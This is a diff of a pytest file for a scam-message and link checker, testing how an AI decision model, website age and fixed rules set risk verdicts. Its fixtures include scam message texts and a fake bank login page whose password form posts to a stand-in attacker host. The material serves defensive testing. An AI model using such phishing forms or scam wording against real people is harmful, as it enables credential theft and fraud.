@@ -7,6 +7,7 @@ import re
 import shutil
 import sqlite3
 import subprocess
+import sys
 from datetime import datetime, timedelta, timezone
 from pathlib import Path
 from typing import Any
@@ -16,13 +17,16 @@ import pytest
 from fastapi.testclient import TestClient
 
 from app import link_sandbox, service
+from app.decide import ai_opinion, scam_probability
 from app.extract import extract_cues, extract_indicators
 from app.link_sandbox import analyze_link_in_sandbox, extract_link_targets_from_record
 from app.lookups import LookupService
 from app.models import Cue, MessageRecord
 from app.sandbox_worker import _single_hop_request, inspect_url_isolated, parse_html_signals
+from app.sarvam import SarvamClient
+from app.schemas import LinkAnalysisOut
 from app.storage import ClueStore
-from tests.test_audit_fixes import _app
+from tests.test_audit_fixes import GUEST, StubSarvam, _app, _send
 
 SCAM_TEXT = (
     "Dear Client Trade Confirmation Details of A/c 91**39013 FA Bal: Rs.352,014 Can Apply for Transfer to Your A/c "
@@ -41,6 +45,9 @@ class FakeAI:
     def chat_completion(self, messages: list[dict[str, str]], **options: Any) -> dict[str, Any]:
         self.calls.append({"text": messages[1]["content"], "system": messages[0]["content"], **options})
         return {"content": self.answers[min(len(self.calls), len(self.answers)) - 1]}
+
+    def decide(self, *_: Any, **__: Any) -> dict[str, Any]:
+        return {}
 
 
 def _cue(kind: str, quote: str) -> dict[str, Any]:
@@ -139,8 +146,8 @@ class Lookups:
     def feed_check(self, domain: str) -> dict[str, Any]:
         return {}
 
-    def web_reports(self, domain: str, **_: Any) -> list[dict[str, str]]:
-        return []
+    def web_research(self, domain: str, **_: Any) -> dict[str, list[dict[str, str]]]:
+        return {"reports": [], "mentions": [], "same_name": []}
 
 
 def _check(
@@ -358,7 +365,7 @@ def test_verdict_is_red_for_a_clear_scam_without_a_link_and_amber_for_one_or_two
     source = Path("web/app.js").read_text(encoding="utf-8")
     functions = "\n".join(
         re.search(rf"^  function {name}\(.*?^  }}$", source, re.S | re.M).group(0)  # type: ignore[union-attr]
-        for name in ("soundsLikeScam", "verdictFor", "plural")
+        for name in ("soundsLikeScam", "onlyPushy", "invitesToKnownSite", "verdictFor", "plural")
     )
     cases = [
         ["impersonation", "threat", "secrecy", "payment_request"], ["payment_request", "reward"],
@@ -370,3 +377,337 @@ def test_verdict_is_red_for_a_clear_scam_without_a_link_and_amber_for_one_or_two
       {{ cues: types.map((type) => ({{ type }})), edges: [], link_analyses: [] }}).tier)));"""
     out = subprocess.run(["node", "-e", script], capture_output=True, text=True, check=True, timeout=20).stdout
     assert json.loads(out) == ["danger", "danger", "caution", "caution", "safe"]
+
+
+INVITE_PAGE = "<title>Muse from Meta</title><p>Meet Muse, your personal AI agent. Open the app on iOS, Android or web.</p>"
+
+
+def test_pushy_wording_does_not_count_against_an_old_website_we_have_read() -> None:
+    result = _check(INVITE_PAGE, start="https://muse.ai/join", age=3299, cues=["reward", "urgency"])
+    assert result.risk_level == "low" and result.known_site_name == "muse"
+    assert not any("tactics" in flag for flag in result.red_flags)
+
+
+@pytest.mark.parametrize(
+    ("page", "options"),
+    [
+        (INVITE_PAGE, {"age": 200}),
+        (INVITE_PAGE, {"age": None}),
+        (INVITE_PAGE, {"start": "https://muse.somehost.com/join"}),
+        (INVITE_PAGE, {"start": "https://muse.vercel.app/join"}),
+        (INVITE_PAGE, {"start": "https://bit.ly/3abc", "end": "https://muse.ai/join"}),
+    ],
+)
+def test_pushy_wording_still_counts_when_the_website_is_young_shared_or_hidden(page: str, options: dict[str, Any]) -> None:
+    result = _check(page, **{"start": "https://muse.ai/join", "age": 3299, "cues": ["reward", "urgency"], **options})
+    assert result.risk_level != "low" and result.known_site_name is None
+
+
+@pytest.mark.parametrize(
+    ("page", "options"),
+    [('<title>Login</title><div id="app"></div><script src="/main.js"></script>', {}), (INVITE_PAGE, {"status": 403})],
+)
+def test_an_old_website_we_could_not_read_is_not_blamed_for_the_wording_but_the_message_is(page: str, options: dict[str, Any]) -> None:
+    result = _check(page, start="https://muse.ai/join", age=3299, cues=["reward"], **options)
+    assert result.risk_level == "low" and result.known_site_name is None  # so only a good answer on the message clears it
+    assert _check(page, start="https://muse.ai/join", age=200, cues=["reward"], **options).risk_level == "medium"
+
+
+def test_a_page_about_something_else_does_not_name_its_website() -> None:
+    result = _check("<title>Ravi's garden blog</title><p>Roses.</p>", start="https://oldblog.in/post", age=3299, cues=["reward"])
+    assert result.risk_level == "low" and result.known_site_name is None
+
+
+@pytest.mark.skipif(shutil.which("node") is None, reason="needs Node.js")
+def test_a_genuine_invite_is_not_called_suspicious_but_a_prize_scam_still_is() -> None:
+    source = Path("web/app.js").read_text(encoding="utf-8")
+    functions = "\n".join(
+        re.search(rf"^  function {name}\(.*?^  }}$", source, re.S | re.M).group(0)  # type: ignore[union-attr]
+        for name in ("soundsLikeScam", "onlyPushy", "invitesToKnownSite", "verdictFor", "plural")
+    )
+    link = {"risk_level": "low", "known_site_name": "muse", "domain_defanged": "muse[.]ai", "domain_age_days": 3299}
+    invite = {
+        "text_masked": "Take a look at Muse. Redeem my code within 48 hours and we'll both get tokens. hxxps://muse[.]ai/join",
+        "cues": [{"type": "urgency"}, {"type": "reward"}], "edges": [], "link_analyses": [link],
+        "indicators": [{"type": "url"}, {"type": "domain"}],
+    }
+    prize = "You won Rs 50,000! Claim within 24 hours: hxxps://muse[.]ai/claim"
+    cases = [
+        invite,
+        {**invite, "text_masked": prize},
+        {**invite, "text_masked": prize + " Meet us at the museum."},
+        {**invite, "cues": [*invite["cues"], {"type": "impersonation"}]},
+        {**invite, "cues": [{"type": "threat"}]},
+        {**invite, "indicators": [*invite["indicators"], {"type": "phone"}]},
+        {**invite, "indicators": [{"type": "upi"}]},
+        {**invite, "link_analyses": []},
+        {**invite, "link_analyses": [link, {**link, "known_site_name": None}]},
+        {**invite, "link_analyses": [{**link, "risk_level": "medium"}]},
+        {**invite, "unchecked_link_count": 1},
+        {**invite, "has_unanalyzed_links": True},
+        {**invite, "sender": {"warnings": ["fake"]}},
+    ]
+    script = f"""{functions}
+    const state = {{ fullGraph: null }};
+    console.log(JSON.stringify({json.dumps(cases)}.map((msg) => verdictFor(msg))));"""
+    out = json.loads(subprocess.run(["node", "-e", script], capture_output=True, text=True, check=True, timeout=20).stdout)
+    assert out[0]["tier"] == "safe" and "9 years" in out[0]["reason"] and "does not prove" in out[0]["reason"]
+    assert [v["tier"] for v in out[1:]] == ["caution"] * 2 + ["danger"] + ["caution"] * 9
+
+
+# ── The decision model ────────────────────────────────────────────────────────
+
+
+def _prism(reply: Any, seen: list[Any] | None = None, status: int = 200) -> SarvamClient:
+    def handler(request: httpx.Request) -> httpx.Response:
+        assert request.url.path == "/v2/systemone"
+        if seen is not None:
+            seen.append(json.loads(request.content))
+        return httpx.Response(status, json=reply)
+
+    client = SarvamClient(api_key="stub", http_client=httpx.Client(transport=httpx.MockTransport(handler)))
+    client.answers_decisions = True  # type: ignore[attr-defined]
+    return client
+
+
+def test_decision_model_is_given_the_message_and_what_we_know_about_the_website() -> None:
+    link = LinkAnalysisOut(
+        target_sha256="x", url_defanged="hxxps://muse[.]ai", domain_defanged="muse[.]ai", risk_level="low",
+        deterministic_floor="low", verdict_title="", plain_summary="", recommended_action="", domain_age_days=3299,
+        page_title="Muse from Meta", analyzed_at="",
+    )
+    seen: list[Any] = []
+    assert scam_probability("Try Muse", [link], _prism({"answers": {"scam": {"type": "noul", "noul": 0.04}}}, seen)) == 0.04
+    assert seen[0]["model"] == "sarvam-prism" and seen[0]["state"] == {
+        "message": "Try Muse",
+        "websites_in_message": [
+            {
+                "website": "muse[.]ai", "website_age_years": 9.0, "page_title": "Muse from Meta", "page_note": None,
+                "link_risk": "low",
+            }
+        ],
+    }
+
+
+@pytest.mark.parametrize(
+    ("reply", "status"),
+    [
+        ({"error": {"message": "busy"}}, 503), ({}, 200), ({"answers": []}, 200), ({"answers": {"scam": 0.01}}, 200),
+        ({"answers": {"scam": {"noul": None}}}, 200), ({"answers": {"scam": {"noul": False}}}, 200),
+        ({"answers": {"scam": {"noul": -1}}}, 200), ({"answers": {"scam": {"noul": "0.01"}}}, 200),
+    ],
+)
+def test_a_missing_or_odd_answer_is_never_read_as_not_a_scam(reply: Any, status: int, monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr("app.decide.BUSY_WAIT_SECONDS", 0)
+    assert scam_probability("Pay now", [], _prism(reply, status=status)) is None
+
+
+def test_a_busy_decision_model_is_asked_once_more(monkeypatch: pytest.MonkeyPatch) -> None:
+    monkeypatch.setattr("app.decide.BUSY_WAIT_SECONDS", 0)
+    replies = [httpx.Response(429, json={}), httpx.Response(200, json={"answers": {"scam": {"noul": 0.97}}})]
+    client = SarvamClient(api_key="stub", http_client=httpx.Client(transport=httpx.MockTransport(lambda _: replies.pop(0))))
+    client.answers_decisions = True  # type: ignore[attr-defined]
+    assert scam_probability("Pay now", [], client) == 0.97 and not replies
+
+
+def test_part_of_a_long_message_is_never_judged_as_the_whole_message() -> None:
+    seen: list[Any] = []
+    assert scam_probability("a" * 12_001, [], _prism({"answers": {"scam": {"noul": 0.01}}}, seen)) is None and not seen
+
+
+def test_only_a_sure_answer_counts() -> None:
+    assert [ai_opinion(p) for p in (None, 0.0, 0.1, 0.11, 0.56, 0.89, 0.9, 1.0)] == [
+        None, "ordinary", "ordinary", None, None, None, "scam", "scam",
+    ]
+
+
+@pytest.mark.skipif(shutil.which("node") is None, reason="needs Node.js")
+def test_decision_model_can_warn_and_can_only_clear_pushy_wording() -> None:
+    source = Path("web/app.js").read_text(encoding="utf-8")
+    functions = "\n".join(
+        re.search(rf"^  function {name}\(.*?^  }}$", source, re.S | re.M).group(0)  # type: ignore[union-attr]
+        for name in ("soundsLikeScam", "onlyPushy", "invitesToKnownSite", "verdictFor", "plural")
+    )
+    base: dict[str, Any] = {"text_masked": "x", "cues": [], "edges": [], "link_analyses": [], "indicators": []}
+    pushy = {**base, "cues": [{"type": "urgency"}], "ai_opinion": "ordinary"}
+    low = {"risk_level": "low", "domain_defanged": "a[.]in", "domain_age_days": 4000}
+    expected = [
+        ({**base, "ai_opinion": "scam"}, "caution"),
+        ({**pushy, "ai_opinion": "scam"}, "danger"),
+        ({**pushy, "ai_opinion": "scam", "campaign_id": "CH-9", "campaign_possible": True}, "danger"),
+        ({**pushy, "campaign_id": "CH-9", "campaign_possible": True}, "caution"),
+        ({**pushy, "ai_opinion": None}, "caution"),
+        (pushy, "safe"),
+        ({**pushy, "link_analyses": [low]}, "safe"),
+        ({**pushy, "link_analyses": [{**low, "page_unread": True}]}, "caution"),
+        ({**pushy, "link_analyses": [{**low, "risk_level": "medium"}]}, "caution"),
+        ({**pushy, "link_analyses": [{**low, "risk_level": "high"}]}, "danger"),
+        ({**pushy, "cues": [{"type": "payment_request"}]}, "safe"),  # "pay the driver", with nowhere to send money
+        ({**pushy, "cues": [{"type": "payment_request"}], "link_analyses": [low]}, "caution"),
+        ({**pushy, "cues": [{"type": "payment_request"}], "indicators": [{"type": "url"}]}, "caution"),
+        ({**pushy, "cues": [{"type": "payment_request"}], "ai_opinion": None}, "caution"),
+        ({**pushy, "cues": [{"type": "threat"}, {"type": "secrecy"}, {"type": "reward"}]}, "danger"),
+        ({**pushy, "indicators": [{"type": "phone"}]}, "caution"),
+        ({**pushy, "indicators": [{"type": "upi"}]}, "caution"),
+        ({**pushy, "sender": {"warnings": ["fake"]}}, "caution"),
+        ({**pushy, "analysis_incomplete": True}, "caution"),
+        ({**pushy, "has_unanalyzed_links": True}, "caution"),
+        ({**base, "ai_opinion": "ordinary", "analysis_incomplete": True}, "caution"),
+    ]
+    script = f"""{functions}
+    const state = {{ fullGraph: null }}, knownCampaignName = () => null;
+    console.log(JSON.stringify({json.dumps([m for m, _ in expected])}.map((msg) => verdictFor(msg).tier)));"""
+    out = json.loads(subprocess.run(["node", "-e", script], capture_output=True, text=True, check=True, timeout=20).stdout)
+    assert out == [tier for _, tier in expected]
+
+
+def test_the_answer_is_saved_shown_to_the_sender_and_hidden_from_everyone_else(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    asked: list[str] = []
+    monkeypatch.setattr("app.service.scam_probability", lambda text, links, client: asked.append(text) or 0.97)
+    app = _app(tmp_path)
+    client = TestClient(app)
+    text = "I sent Rs 5,000 to you by mistake, please return it"
+    record = _send(client, text).json()["record"]
+    assert record["ai_opinion"] == "scam"
+    assert _send(client, text).json()["record"]["ai_opinion"] == "scam" and asked == [text]  # saved, not asked again
+    assert client.get(f"/api/messages/{record['id']}", headers=GUEST).json()["ai_opinion"] == "scam"
+    stranger = TestClient(app).get(f"/api/messages/{record['id']}", headers={"X-Device-ID": "device_other_0002"}).json()
+    assert stranger["redacted"] is True and stranger["ai_opinion"] is None
+
+
+def test_the_decision_model_is_not_asked_when_the_wording_could_not_be_read(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    asked: list[str] = []
+    monkeypatch.setattr("app.service.scam_probability", lambda text, links, client: asked.append(text) or 0.01)
+    record = _send(TestClient(_app(tmp_path, StubSarvam(tmp_path, fail_chat=True))), "Share the code now or lose it").json()["record"]
+    assert record["analysis_incomplete"] is True and record["ai_opinion"] is None and not asked
+
+
+class TwoModels(FakeAI):
+    """The chat model and the decision model, each with its own answer."""
+
+    def __init__(self, chance: float | None, chat: dict[str, Any] | None = None) -> None:
+        super().__init__(chat if chat is not None else {})
+        self.chance = chance
+        self.evidence: list[dict[str, Any]] = []
+
+    def decide(self, state: dict[str, Any], questions: dict[str, Any], **_: Any) -> dict[str, Any]:
+        self.evidence.append(state)
+        return {} if self.chance is None else {"scam": {"noul": self.chance}}
+
+
+SHOP = "<title>Meadow Milk</title><p>Trial pack Rs 90. Pay by UPI. Call 9876543210.</p>"
+CALLS_IT_FAKE = {
+    "risk_level": "high", "verdict_title": "Fake milk shop", "plain_summary": "This page asks for money.",
+    "recommended_action": "Do not open it.", "warning_signs": ["asks_for_payment"], "page_summary": "Sells milk.",
+}
+
+
+@pytest.mark.parametrize(
+    ("chance", "age", "risk"),
+    [
+        (0.6, 200, "high"),  # not sure either way, so the chat model's reason stands
+        (None, 200, "high"),  # no answer, so everything stays as it was
+        (0.2, 200, "low"),
+        (0.6, 3000, "medium"),  # an old website needs more than a guess to be red, but may have been hacked
+        (0.4, 3000, "low"),
+        (0.97, 3000, "high"),  # both models agree
+    ],
+)
+def test_decision_model_weighs_the_chat_models_opinion_of_a_website(chance: float | None, age: int, risk: str) -> None:
+    result = _check(SHOP, age=age, ai=TwoModels(chance, CALLS_IT_FAKE))
+    assert result.risk_level == risk
+    if risk == "low":
+        assert "Fake" not in result.verdict_title and result.page_summary == "Sells milk."
+
+
+@pytest.mark.parametrize(
+    ("chance", "age", "risk"),
+    [
+        (0.97, 3000, "medium"),  # almost sure, but nothing else against it
+        (0.97, 200, "medium"),
+        (0.97, 80, "high"),  # and the website is new
+        (0.85, 80, "medium"),
+        (0.75, 80, "low"),
+    ],
+)
+def test_decision_model_warns_when_the_chat_model_misses_a_scam(chance: float, age: int, risk: str) -> None:
+    missed = {**CALLS_IT_FAKE, "risk_level": "low", "verdict_title": "Ordinary milk shop", "warning_signs": []}
+    result = _check(SHOP, age=age, ai=TwoModels(chance, missed))
+    assert result.risk_level == risk and (risk == "low" or "Ordinary" not in result.verdict_title)
+
+
+@pytest.mark.parametrize("level", ["medium", "high"])
+def test_an_old_website_is_not_called_fake_when_the_decision_model_is_unsure(level: str) -> None:
+    result = _check(SHOP, age=3000, ai=TwoModels(0.66, {**CALLS_IT_FAKE, "risk_level": level}))
+    assert result.risk_level == "medium" and "Fake" not in result.verdict_title
+
+
+def test_decision_model_never_clears_what_the_fixed_rules_found() -> None:
+    page = '<title>HDFC Bank NetBanking</title><form action="https://collect.evil.top/x"><input type=password></form>'
+    assert _check(page, age=20, ai=TwoModels(0.0, CALLS_IT_FAKE)).risk_level == "high"
+    new = _check(SHOP, age=20, ai=TwoModels(0.0, CALLS_IT_FAKE))
+    assert new.risk_level == "medium" and new.verdict_title == "This website is very new" and "20 days old" in new.plain_summary
+
+
+def test_a_search_hit_does_not_count_when_the_decision_model_disagrees(monkeypatch: pytest.MonkeyPatch) -> None:
+    post = {"source": "Reddit", "title": "Is it a scam? No, it is genuine", "url": "https://www.reddit.com/r/india/1"}
+    hit = {"reports": [post], "mentions": [{"found_on": "reddit.com", "title": post["title"], "text": ""}], "same_name": []}
+    monkeypatch.setattr(Lookups, "web_research", lambda self, domain, **_: hit)
+    assert _check(SHOP, age=200, ai=TwoModels(None)).risk_level == "medium"
+    fine = _check(SHOP, age=200, ai=TwoModels(0.1))
+    assert fine.risk_level == "low" and fine.web_reports[0]["source"] == "Reddit"  # still linked, so people can judge
+    assert "People have posted" not in _check(SHOP, age=20, ai=TwoModels(0.1)).verdict_title
+
+
+def test_decision_model_gets_the_page_without_phone_numbers_and_is_not_asked_about_known_websites() -> None:
+    ai = TwoModels(0.2)
+    _check(SHOP, age=200, ai=ai)
+    [evidence] = ai.evidence
+    assert "Trial pack" in evidence["page_text"] and "9876543210" not in json.dumps(evidence)
+    known = TwoModels(0.99)
+    assert _check(SHOP, start="https://www.hdfcbank.com/offers", ai=known).risk_level == "low" and not known.evidence
+
+
+class LinkAI(StubSarvam):
+    """Finds nothing in the wording, and answers when it is asked about a link."""
+
+    def chat_completion(self, messages: list[dict[str, str]], **options: Any) -> dict[str, Any]:  # type: ignore[override]
+        if "UNTRUSTED_LINK_EVIDENCE" in messages[1]["content"]:
+            return {"content": json.dumps({**CALLS_IT_FAKE, "risk_level": "low", "warning_signs": []})}
+        return super().chat_completion(messages, **options)
+
+
+def test_the_decision_model_is_not_asked_once_the_daily_budget_is_used_up(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    asked: list[str] = []
+    monkeypatch.setattr("app.service.scam_probability", lambda text, links, client: asked.append(text) or 0.5)
+    client = TestClient(_app(tmp_path, LinkAI(tmp_path), daily_server_cap=2))
+    rid = _send(client, "Look at this shop https://meadow-milk.in/offers").json()["record"]["id"]
+    for _ in range(4):
+        client.post(f"/api/messages/{rid}/analyze-links", json={"force_refresh": True}, headers=GUEST)
+    assert len(asked) == 2  # the first check, and one more before the budget ran out
+
+
+def test_the_message_is_judged_again_after_its_links_are_checked_again(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    answers = [0.5, 0.97, None]
+    monkeypatch.setattr("app.service.scam_probability", lambda text, links, client: answers.pop(0))
+    client = TestClient(_app(tmp_path, LinkAI(tmp_path)))
+    rid = _send(client, "Look at this shop https://meadow-milk.in/offers").json()["record"]["id"]
+    again = lambda: client.post(f"/api/messages/{rid}/analyze-links", json={"force_refresh": True}, headers=GUEST).json()  # noqa: E731
+    saved = lambda: client.get(f"/api/messages/{rid}", headers=GUEST).json()["ai_opinion"]  # noqa: E731
+    assert saved() is None
+    assert again()["ai_opinion"] == "scam" and saved() == "scam"
+    assert again()["ai_opinion"] == "scam" and saved() == "scam"  # no answer keeps the earlier one
+
+
+@pytest.mark.skipif(sys.platform != "linux", reason="the limits only exist on Linux")
+def test_the_locked_down_opener_has_enough_memory_to_open_a_page() -> None:
+    script = (
+        "import app.sandbox_worker as w; w.apply_process_rlimits(); import http.client, ssl;"
+        "contexts = [ssl.create_default_context() for _ in range(3)]; page = bytearray(24 * 1024 * 1024); print(len(page))"
+    )
+    done = subprocess.run([sys.executable, "-c", script], capture_output=True, text=True, timeout=30)
+    assert done.returncode == 0 and done.stdout.strip() == str(24 * 1024 * 1024), done.stderr
